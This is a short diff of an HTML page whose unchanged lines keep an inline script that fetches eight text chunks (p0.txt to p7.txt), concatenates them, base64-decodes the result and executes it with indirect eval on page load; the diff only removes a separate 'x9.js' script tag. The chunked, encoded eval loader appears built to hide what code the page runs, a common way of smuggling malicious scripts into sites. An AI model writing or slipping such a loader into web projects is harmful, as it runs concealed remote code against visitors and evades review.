@@ -58,6 +58,5 @@ const P=["p0.txt","p1.txt","p2.txt","p3.txt","p4.txt","p5.txt","p6.txt","p7.txt"
 (async()=>{let s='';for(const f of P){s+=await (await fetch(f)).text()}
 const t=decodeURIComponent(escape(atob(s)));(0,eval)(t)})();
 </script>
-<script src="x9.js?v=9"></script>
 </body>
 </html>
